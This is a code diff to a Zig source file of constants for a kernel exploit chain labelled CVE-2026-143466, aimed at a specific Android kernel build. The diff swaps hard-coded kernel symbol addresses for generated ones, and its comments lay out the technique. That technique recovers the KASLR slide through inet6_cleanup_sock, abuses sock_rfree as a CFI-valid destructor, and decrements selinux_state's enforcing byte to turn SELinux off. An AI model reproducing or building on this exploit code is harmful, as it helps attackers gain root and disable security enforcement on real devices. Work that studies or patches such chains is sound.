@@ -1,19 +1,26 @@
 //! Kernel-side constants and structure offsets for the CVE-2026-143466 chain
 //! on 6.18.21-android17-5-gc3cd730ba182-abogki587179908-4k.
 //!
+//! Kernel image symbol addresses are generated from `kernel/syms.txt` into
+//! `kernel_addrs.zig` (`tools/gen_kernel_addrs.py`); update that file via the
+//! script after a kernel upgrade.  Offsets/geometry below still need a manual
+//! review against the new kernel's BTF if the structures changed.
+//!
 //! Snapshot link base is 0xffffffc080000000; every kernel-image symbol used
 //! at runtime must be `link_addr + slide`.  Direct-map (cred, np, B) pointers
 //! come straight from kernel probes and need no slide.
 
+const addrs = @import("kernel_addrs.zig");
+
 // ---- link-time symbols (add slide) ---------------------------------------
 
 /// `inet6_cleanup_sock` — kprobe here gives us `ip` (slide) and `np` (sk+0x358).
-pub const LINK_INET6_CLEANUP_SOCK: u64 = 0xffffffc08032708c;
+pub const LINK_INET6_CLEANUP_SOCK: u64 = addrs.INET6_CLEANUP_SOCK;
 /// `sock_rfree` — kCFI-valid skb destructor (`typeid = 0x121b693e`).
-pub const LINK_SOCK_RFREE: u64 = 0xffffffc08023a290;
+pub const LINK_SOCK_RFREE: u64 = addrs.SOCK_RFREE;
 /// `struct selinux_state` (BTF offset 0: `bool enforcing`); subtracting 1
 /// from its low u32 clears the low byte (1 -> 0) without touching neighbors.
-pub const LINK_SELINUX_STATE: u64 = 0xffffffc082969630;
+pub const LINK_SELINUX_STATE: u64 = addrs.SELINUX_STATE;
 /// `__sk_mem_reduce_allocated` is reached through `sock_rfree`; the target
 /// kernel's `sk_mem_pcpu_rsv` batching kicks in when the *new* 32-bit value
 /// is <= -256.  Our write targets always end up at 0 or -1, so we stay clear.
